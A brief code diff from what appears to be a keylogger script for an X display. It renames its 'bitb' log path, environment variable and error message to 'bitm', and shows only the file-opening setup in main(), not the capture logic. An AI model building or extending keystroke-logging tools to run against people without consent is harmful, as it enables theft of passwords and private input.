@@ -241,7 +241,7 @@ def run_keymap_keylogger(logfile, display_str):
 
 
 def main():
-    logpath = os.environ.get("BITB_KEYLOG_PATH", "/opt/bitb-keylogs/keylog.txt")
+    logpath = os.environ.get("bitm_KEYLOG_PATH", "/opt/bitm-keylogs/keylog.txt")
     display_str = os.environ.get("DISPLAY", ":0")
     if len(sys.argv) >= 2:
         logpath = sys.argv[1]
@@ -249,7 +249,7 @@ def main():
     try:
         logfile = open(logpath, "a", encoding="utf-8")
     except OSError as e:
-        print(f"bitb-keylogger: cannot open {logpath}: {e}", file=sys.stderr)
+        print(f"bitm-keylogger: cannot open {logpath}: {e}", file=sys.stderr)
         return 1
 
     try:
